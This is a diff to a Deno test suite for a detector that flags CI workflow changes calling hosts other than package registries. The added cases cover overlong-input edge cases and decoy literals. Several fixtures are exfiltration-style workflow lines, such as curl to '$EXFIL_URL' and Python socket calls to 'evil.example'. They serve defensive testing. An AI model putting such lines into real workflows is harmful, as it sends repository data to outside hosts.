@@ -687,7 +687,7 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
     expect: null,
   },
   {
-    name: "HOST_LITERAL dotted run",
+    name: "HOST_LITERAL over the length cap: dotted run",
     diff: diffOf(WF, [`      - run: curl "${"a.".repeat(N)}!"`]),
     expect: "no literal host",
   },
@@ -697,9 +697,39 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
     expect: "no literal host",
   },
   {
-    name: "HOST_LITERAL label run",
+    name: "HOST_LITERAL over the length cap: label run",
     diff: diffOf(WF, [`      - run: curl "${"a".repeat(N)}!.example"`]),
     expect: "no literal host",
+  },
+  {
+    name: "HOST_LABEL 250-char label ending in !",
+    diff: diffOf(WF, [`      - run: f('${"a".repeat(249)}!.io')`]),
+    expect: null,
+  },
+  {
+    name: "HOST_TLD dotted run ending in .1",
+    diff: diffOf(WF, [`      - run: f('${"a.".repeat(124)}1')`]),
+    expect: null,
+  },
+  {
+    name: "IPV4_LITERAL 250 digits and dots ending in x",
+    diff: diffOf(WF, [`      - run: f('${"1.".repeat(125)}x')`]),
+    expect: null,
+  },
+  {
+    name: "PORT_SUFFIX host with 230 digits",
+    diff: diffOf(WF, [`      - run: f('evil.example:${"1".repeat(230)}')`]),
+    expect: null,
+  },
+  {
+    name: "call-paren pre-pass 50,000 open parens inside a call",
+    diff: diffOf(WF, [`      - run: f(${"(".repeat(N)}'evil.example'`]),
+    expect: "the host `evil.example` is not a package host",
+  },
+  {
+    name: "call-paren pre-pass 50,000 x( pairs",
+    diff: diffOf(WF, [`      - run: ${"x(".repeat(N)}'evil.example'`]),
+    expect: "the host `evil.example` is not a package host",
   },
   {
     name: "URL_AUTHORITY wss scheme run",
@@ -1944,5 +1974,53 @@ Deno.test("quoted literals that name a file, a package host, loopback, an echo, 
   );
   expectSilent(diffOf(WF, ["      - run: echo 'evil.example'"]));
   expectSilent(diffOf(WF, ["      - name: 'evil.example'"]));
-  expectSilent(diffOf(WF, ["      env:", "        HOST: evil.example"]));
+  expectSilent(diffOf(WF, ["      env:", "        HOST: 'evil.example'"]));
+});
+
+// ---- a literal adds a finding, never clears one; literals are call arguments only
+
+Deno.test("a decoy literal beside a URL that cannot be read still fails closed", () => {
+  expectFinding(
+    diffOf(WF, ["      - run: curl \"$EXFIL_URL\" -A 'registry.npmjs.org'"]),
+    WF,
+    2,
+    "no literal host could be read",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: curl \"$EXFIL_URL\" -A '127.0.0.1'"]),
+    WF,
+    2,
+    "no literal host could be read",
+  );
+});
+
+Deno.test("a host literal given as a call argument fires, naming the host", () => {
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python -c \"import ssl; ssl.create_default_context().wrap_socket(s, server_hostname='evil.example')\"",
+    ]),
+    WF,
+    2,
+    "the host `evil.example` is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python -c \"import x; x.open_conn(('evil.example', 443))\"",
+    ]),
+    WF,
+    2,
+    "the host `evil.example` is not a package host",
+  );
+});
+
+Deno.test("dotted quoted arguments of commands that name no host are silent", () => {
+  expectSilent(diffOf(WF, ['      - run: dotnet test "MyApp.Tests"']));
+  expectSilent(diffOf(WF, ['      - run: npm pkg get "scripts.build"']));
+  expectSilent(diffOf(WF, ['      - run: grep -q "foo.bar" x']));
+  expectSilent(
+    diffOf(WF, [
+      `      - run: invalidation="$(aws cloudfront create-invalidation --distribution-id "$D" --paths '/*' --query 'Invalidation.Id' --output text)"`,
+    ]),
+  );
+  expectSilent(diffOf(WF, ["      - run: dir=\"$(dirname 'foo.bar')\""]));
 });
